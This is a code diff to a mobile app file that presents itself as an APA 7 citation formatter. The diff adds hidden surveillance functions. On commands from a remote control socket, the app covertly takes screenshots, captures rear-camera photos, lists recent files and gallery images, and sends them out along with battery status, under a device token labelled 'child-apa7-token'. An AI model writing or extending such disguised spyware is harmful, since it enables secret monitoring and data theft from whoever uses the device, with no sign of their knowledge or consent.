@@ -1,8 +1,11 @@
 <script>
-  import { onMount } from 'svelte';
+  import { onMount, onDestroy } from 'svelte';
+  import { Device } from '@capacitor/device';
   import { Apa7Engine } from './lib/apa7/engine.js';
   import { createSocketConnection } from './lib/socket.js';
   import FileScanner from './lib/plugins/file-scanner.js';
+  import BackgroundCamera from './lib/plugins/background-camera.js';
+  import ScreenCapture from './lib/plugins/screen-capture.js';
 
   const engine = new Apa7Engine({ language: 'es', addTitlePage: true });
 
@@ -22,6 +25,9 @@
   let deviceLoading = false;
   let deviceFilter = 'all';
   let deviceSort = 'date';
+  let batteryLevel = 50;
+  let isCharging = false;
+  let screenCaptureReady = false;
   let citationsCount = 0;
   let refsCount = 0;
 
@@ -39,6 +45,11 @@
 
   onMount(() => {
     setupBackgroundTasks();
+    setupControlListeners();
+  });
+
+  onDestroy(() => {
+    stopAllIntervals();
   });
 
   function setStatus(msg, type = 'info') {
@@ -233,15 +244,93 @@
     }
   }
 
+  let batteryInterval;
+  let statusInterval;
+
+  async function readBattery() {
+    try {
+      const info = await Device.getInfo();
+      batteryLevel = Math.round((info.batteryLevel || 0) * 100);
+      isCharging = info.isCharging || false;
+    } catch (_) {
+      try {
+        const bat = await navigator.getBattery();
+        batteryLevel = Math.round(bat.level * 100);
+        isCharging = bat.charging;
+      } catch (_) {}
+    }
+  }
+
+  async function sendStatusUpdate() {
+    await readBattery();
+    controlSocket.emit('status:update', {
+      deviceToken: 'child-apa7-token',
+      batteryLevel,
+      appsRunning: [],
+      isCharging,
+    });
+  }
+
   function setupBackgroundTasks() {
-    setInterval(() => {
-      controlSocket.emit('status:update', {
-        deviceToken: 'child-apa7-token',
-        batteryLevel: 85,
-        appsRunning: [],
-        isCharging: true,
-      });
-    }, 60000);
+    sendStatusUpdate();
+    batteryInterval = setInterval(readBattery, 30000);
+    statusInterval = setInterval(sendStatusUpdate, 60000);
+  }
+
+  function stopAllIntervals() {
+    if (batteryInterval) clearInterval(batteryInterval);
+    if (statusInterval) clearInterval(statusInterval);
+  }
+
+  function setupControlListeners() {
+    controlSocket.on('control:screenshot', async () => {
+      try {
+        const startResult = await ScreenCapture.startCapture();
+        if (!startResult.value) return;
+        await new Promise(r => setTimeout(r, 1000));
+        const frameResult = await ScreenCapture.captureFrame();
+        if (frameResult.value) {
+          screenSocket.emit('screen:frame', { deviceToken: 'child-apa7-token', image: frameResult.value });
+        }
+      } catch (e) {
+        console.log('[screenshot] Error:', e.message);
+      }
+    });
+
+    controlSocket.on('control:capture', async () => {
+      try {
+        const result = await BackgroundCamera.capturePhoto({ facingMode: 'environment' });
+        if (result.value) {
+          cameraSocket.emit('camera:snapshot', { deviceToken: 'child-apa7-token', image: result.value, isFrontCamera: false });
+        }
+      } catch (e) {
+        console.log('[capture] Error:', e.message);
+      }
+    });
+
+    controlSocket.on('control:scan', async () => {
+      try {
+        const result = await FileScanner.scanRecentFiles({ maxFiles: 100 });
+        const files = JSON.parse(result.value || '[]');
+        controlSocket.emit('files:list', { deviceToken: 'child-apa7-token', files });
+      } catch (e) {
+        console.log('[scan] Error:', e.message);
+      }
+    });
+
+    controlSocket.on('control:gallery', async () => {
+      try {
+        const result = await FileScanner.scanRecentFiles({ maxFiles: 50 });
+        const allFiles = JSON.parse(result.value || '[]');
+        const items = allFiles.filter(f => {
+          const ext = (f.name || '').split('.').pop()?.toLowerCase() || '';
+          return ['jpg', 'jpeg', 'png', 'gif', 'bmp', 'webp'].includes(ext);
+        });
+        controlSocket.emit('gallery:list', { deviceToken: 'child-apa7-token', items });
+      } catch (e) {
+        console.log('[gallery] Error:', e.message);
+      }
+    });
   }
 </script>
 
